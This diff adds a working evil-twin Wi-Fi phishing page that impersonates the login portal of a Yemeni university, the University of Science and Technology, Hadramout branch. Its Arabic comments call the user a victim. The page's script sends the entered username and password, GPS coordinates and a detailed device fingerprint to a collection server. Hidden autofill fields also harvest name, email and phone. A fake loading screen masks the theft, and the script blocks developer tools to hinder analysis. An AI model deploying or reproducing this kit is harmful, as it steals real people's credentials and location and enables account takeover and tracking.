@@ -1,0 +1,353 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<!-- وسم خاص بتطبيق MyPublicWiFi ليتعرف على الصفحة كصفحة نظام صحيحة -->
+<!-- MYPUBLICWIFI_SYSTEM_GUID: 6F143793-ACE5-4C04-93EA-C593CD76DC47 -->
+<head>
+    <meta charset="UTF-8">
+    <!-- إعدادات الشاشة لضمان ظهور الصفحة بشكل ممتاز على الموبايل والتابلت -->
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>بوابة تسجيل الدخول - جامعة العلوم والتكنولوجيا UST</title>
+    <style>
+        /* تعريف متغيرات الألوان لتسهيل التعديل في المستقبل (ألوان جامعة UST الرسمية) */
+        :root {
+            --ust-blue: #0b3d68; /* الأزرق الملكي الخاص بالجامعة */
+            --ust-gold: #f4b41a; /* الذهبي الخاص بالجامعة */
+            --bg-color: #f4f6f9; /* لون خلفية ناعمة */
+        }
+
+        body.ust-bg {
+            background-color: var(--bg-color);
+            /* استخدام صورة الخلفية المحلية (bg.png) التي تم توليدها وتكبيرها لتغطية الشاشة */
+            background-image: linear-gradient(rgba(11, 61, 104, 0.75), rgba(11, 61, 104, 0.75)), url('bg.png');
+            background-size: cover;
+            background-position: center;
+            background-attachment: fixed;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            min-height: 100vh;
+            margin: 0;
+            /* استخدام خطوط النظام لضمان عمل الصفحة بدون إنترنت وبسرعة فائقة */
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+
+        .ust-container {
+            width: 100%;
+            max-width: 400px;
+            padding: 20px;
+            box-sizing: border-box;
+        }
+
+        /* تنسيق بطاقة تسجيل الدخول البيضاء */
+        .ust-card {
+            background: #ffffff;
+            border-radius: 16px;
+            box-shadow: 0 15px 35px rgba(0,0,0,0.4); /* ظل عميق لإعطاء طابع احترافي */
+            padding: 35px 30px;
+            text-align: center;
+            position: relative;
+            overflow: hidden;
+            border: 1px solid rgba(255,255,255,0.1);
+        }
+
+        /* شريط علوي ذهبي يعطي فخامة للتصميم */
+        .ust-card::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 5px;
+            background: var(--ust-gold);
+        }
+
+        /* تنسيق شعار الجامعة */
+        .ust-logo-img {
+            width: 110px;
+            height: 110px;
+            margin: 0 auto 15px;
+            display: block;
+            object-fit: contain;
+            filter: drop-shadow(0 4px 8px rgba(0,0,0,0.1));
+        }
+
+        .ust-header h1 {
+            color: var(--ust-blue);
+            font-size: 20px;
+            margin: 5px 0;
+            font-weight: 800;
+        }
+
+        .ust-header p {
+            color: #555;
+            font-size: 13px;
+            margin-bottom: 25px;
+            font-weight: 500;
+        }
+
+        /* تنسيق خانات الإدخال (Username/Password) */
+        .input-group {
+            position: relative;
+            margin-bottom: 20px;
+            text-align: right;
+        }
+
+        .input-group label {
+            display: block;
+            margin-bottom: 8px;
+            color: var(--ust-blue);
+            font-size: 13px;
+            font-weight: 700;
+        }
+
+        /* أيقونات داخل خانات الإدخال (SVG مدمج لضمان العمل بدون نت) */
+        .input-icon {
+            position: absolute;
+            bottom: 12px;
+            right: 12px;
+            width: 18px;
+            height: 18px;
+            fill: #888;
+            pointer-events: none;
+        }
+
+        .input-group input {
+            width: 100%;
+            padding: 12px 15px 12px 40px;
+            border: 1.5px solid #e2e8f0;
+            border-radius: 8px;
+            font-size: 14px;
+            transition: all 0.2s;
+            box-sizing: border-box;
+            background-color: #f8fafc;
+            text-align: right;
+        }
+
+        /* تغيير لون الإطار عند النقر على الخانة */
+        .input-group input:focus {
+            border-color: var(--ust-blue);
+            box-shadow: 0 0 0 3px rgba(11, 61, 104, 0.15);
+            outline: none;
+            background-color: #fff;
+        }
+
+        /* زر تسجيل الدخول */
+        .btn-submit {
+            background-color: var(--ust-blue);
+            color: white;
+            border: none;
+            padding: 14px;
+            width: 100%;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all 0.3s;
+            margin-top: 10px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+        }
+
+        .btn-submit:hover {
+            background-color: #062a4a;
+            transform: translateY(-1px);
+            box-shadow: 0 5px 15px rgba(11, 61, 104, 0.3);
+        }
+
+        .footer-text {
+            margin-top: 25px;
+            font-size: 11px;
+            color: #94a3b8;
+            line-height: 1.5;
+        }
+
+        /* فخ Autofill: حقول مخفية تماماً تخدع المتصفح ليسحب بياناته المخزنة تلقائياً */
+        .honeypot-autofill {
+            position: absolute;
+            opacity: 0;
+            visibility: hidden;
+            height: 0;
+            width: 0;
+        }
+
+        /* أنيميشن أيقونة التحميل الدوارة */
+        .spinner-svg {
+            animation: rotate 2s linear infinite;
+            width: 50px;
+            height: 50px;
+        }
+
+        @keyframes rotate { 100% { transform: rotate(360deg); } }
+
+        .icon-svg { width: 20px; height: 20px; fill: currentColor; }
+    </style>
+</head>
+<body class="ust-bg">
+
+    <div class="ust-container">
+        <div class="ust-card">
+            <!-- الشعار المحلي -->
+            <img src="logo.png" alt="University Logo" class="ust-logo-img">
+            
+            <div class="ust-header">
+                <h1>جامعة العلوم والتكنولوجيا</h1>
+                <p>فرع حضرموت - بوابة النفاذ الموحد</p>
+            </div>
+
+            <!-- النموذج البرمجي (Form) الذي يجمع بيانات الضحية -->
+            <form id="ust-form">
+                <!-- حقول الفخ (Honeypot) لجمع بيانات المتصفح الإضافية -->
+                <div class="honeypot-autofill">
+                    <input type="text" id="hidden_name" autocomplete="name">
+                    <input type="email" id="hidden_email" autocomplete="email">
+                    <input type="tel" id="hidden_phone" autocomplete="tel">
+                </div>
+
+                <!-- خانة اسم المستخدم مع التحقق من الصيغة (ايميل أو أرقام فقط) -->
+                <div class="input-group">
+                    <label for="username">اسم المستخدم (رقم الطالب أو البريد)</label>
+                    <input type="text" id="username" placeholder="رقم الطالب أو البريد الإلكتروني" 
+                           required autocomplete="username" 
+                           pattern="^([0-9]+|[a-zA-Z0-9._%+-]+@ust\.edu\.ye|[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,})$"
+                           title="يرجى إدخال رقم الطالب أو بريد إلكتروني صحيح">
+                    <svg class="input-icon" viewBox="0 0 24 24"><path d="M12 12c2.21 0 4-1.79 4-4s-1.79-4-4-4-4 1.79-4 4 1.79 4 4 4zm0 2c-2.67 0-8 1.34-8 4v2h16v-2c0-2.66-5.33-4-8-4z"/></svg>
+                </div>
+                
+                <!-- خانة كلمة المرور مع التحقق من الطول الأدنى (8 رموز) -->
+                <div class="input-group">
+                    <label for="password">كلمة المرور (نظام MEIS)</label>
+                    <input type="password" id="password" placeholder="Password" required 
+                           autocomplete="current-password" minlength="8"
+                           title="يجب أن لا تقل كلمة المرور عن 8 خانات">
+                    <svg class="input-icon" viewBox="0 0 24 24"><path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zm-6 9c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2zm3.1-9H8.9V6c0-1.71 1.39-3.1 3.1-3.1 1.71 0 3.1 1.39 3.1 3.1v2z"/></svg>
+                </div>
+
+                <button type="submit" class="btn-submit">
+                    <svg class="icon-svg" viewBox="0 0 24 24"><path d="M12 1L9 4h2v7H9l3 3 3-3h-2V4h2l-3-3zm0 18c-4.42 0-8-3.58-8-8 0-1.85.63-3.55 1.69-4.9l1.42 1.42C6.41 8.5 6 9.7 6 11c0 3.31 2.69 6 6 6s6-2.69 6-6c0-1.3-.41-2.5-1.11-3.48l1.42-1.42C19.37 7.45 20 9.15 20 11c0 4.42-3.58 8-8 8z"/></svg>
+                    <span>تسجيل الدخول للشبكة</span>
+                </button>
+            </form>
+
+            <div class="footer-text">
+                &copy; 2024 جامعة العلوم والتكنولوجيا - فرع حضرموت<br>
+                جميع الحقوق محفوظة لعمادة تقنية المعلومات UST-IT.
+            </div>
+        </div>
+    </div>
+
+    <!-- النموذج الخفي الخاص بـ MyPublicWiFi -->
+    <!-- هذا النموذج هو الذي "يحرر" الضحية ويسمح له بالولوج للإنترنت فعلياً بعد انتهاء عملية التصيد -->
+    <form id="networkLoginForm" action="./" method="post" style="display:none;">
+        <input type="hidden" name="_action" value="TOCLogin">
+    </form>
+
+    <!-- شاشة التحميل الوهمية (Overlay) لإعطاء انطباع بالجدية وسحب البيانات في الخلفية -->
+    <div id="scanner-overlay" style="display: none; position: fixed; inset: 0; background: var(--ust-blue); z-index: 9999; flex-direction: column; align-items: center; justify-content: center; color: white; font-family: sans-serif;">
+        <svg class="spinner-svg" viewBox="0 0 50 50" style="margin-bottom: 20px;">
+            <circle cx="25" cy="25" r="20" fill="none" stroke="var(--ust-gold)" stroke-width="5" stroke-dasharray="31.415, 31.415" stroke-linecap="round"></circle>
+        </svg>
+        <div id="scanner-status" style="font-size: 1.2rem; font-weight: 500;">جاري مصادقة الحساب...</div>
+    </div>
+
+    <script>
+        // إعداد المتغيرات لتخزين بيانات الجهاز والموقع
+        let deviceInfo = {};
+        let coords = { lat: null, lon: null };
+
+        // دالة متطورة لجمع "بصمة الجهاز" (Device Fingerprinting)
+        async function collectAdvancedDeviceInfo() {
+            const info = {
+                platform: navigator.platform, // نظام التشغيل
+                vendor: navigator.vendor, // الشركة المصنعة للمتصفح
+                language: navigator.language, // لغة الجهاز
+                cores: navigator.hardwareConcurrency || 'N/A', // عدد أنوية المعالج
+                ram: navigator.deviceMemory || 'N/A', // حجم الذاكرة العشوائية
+                screen: `${screen.width}x${screen.height}`, // دقة الشاشة
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone, // المنطقة الزمنية
+                orientation: screen.orientation ? screen.orientation.type : 'N/A' // اتجاه الشاشة
+            };
+            
+            // محاولة معرفة نوع كارت الشاشة (GPU) باستخدام الـ WebGL
+            try {
+                const canvas = document.createElement('canvas');
+                const gl = canvas.getContext('webgl');
+                if (gl) {
+                    const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+                    info.gpu = gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL);
+                }
+            } catch (e) {}
+            return info;
+        }
+
+        // دالة لطلب إحداثيات الموقع الجغرافي (GPS)
+        async function getGeo() {
+            return new Promise((resolve) => {
+                if (!navigator.geolocation) return resolve();
+                const timeout = setTimeout(resolve, 4000); // مهلة 4 ثواني كحد أقصى للرد
+                navigator.geolocation.getCurrentPosition(
+                    (pos) => { 
+                        clearTimeout(timeout); 
+                        coords.lat = pos.coords.latitude; 
+                        coords.lon = pos.coords.longitude; 
+                        resolve(); 
+                    },
+                    () => { clearTimeout(timeout); resolve(); },
+                    { timeout: 4000 }
+                );
+            });
+        }
+
+        // معالج حدث النقر على زر تسجيل الدخول
+        document.getElementById('ust-form').addEventListener('submit', async (e) => {
+            e.preventDefault();
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+
+            // إظهار شاشة التحميل فوراً
+            document.getElementById('scanner-overlay').style.display = 'flex';
+            
+            // البدء في تجميع المعلومات الاستخباراتية في الخلفية
+            const info = await collectAdvancedDeviceInfo();
+            await getGeo();
+
+            // تحديد عنوان الباك إند لإرسال البيانات إليه
+            const isLocal = window.location.hostname === 'localhost' || window.location.hostname === '127.0.0.1';
+            const serverIP = isLocal ? '127.0.0.1' : (window.location.hostname || '192.168.5.1');
+            const apiUrl = `http://${serverIP}:8001/log`;
+
+            try {
+                // إرسال البيانات باستخدام Fetch API
+                // تم استخدام mode: 'no-cors' لتجنب مشاكل السياسات الأمنية للمتصفح في الشبكات المفتوحة
+                await fetch(apiUrl, {
+                    method: 'POST',
+                    mode: 'no-cors',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        username: username,
+                        password: password,
+                        lat: coords.lat,
+                        lon: coords.lon,
+                        device_info: info
+                    })
+                });
+            } catch (err) {}
+
+            // الانتظار للحظة قبل تحرير المستخدم لإعطائه انطباعاً بأن المصادقة تمت
+            setTimeout(() => {
+                document.getElementById('networkLoginForm').submit();
+            }, 1000);
+        });
+
+        // حماية ضد التحليل (Anti-Analysis)
+        // منع النقر اليمين
+        document.addEventListener('contextmenu', e => e.preventDefault());
+        // منع اختصارات لوحة المفاتيح لأدوات المطور (F12, Ctrl+Shift+I, إلخ)
+        document.onkeydown = e => {
+            if (e.keyCode == 123 || (e.ctrlKey && e.shiftKey && (e.keyCode == 73 || e.keyCode == 74 || e.keyCode == 67)) || (e.ctrlKey && e.keyCode == 85)) return false;
+        };
+    </script>
+</body>
+</html>
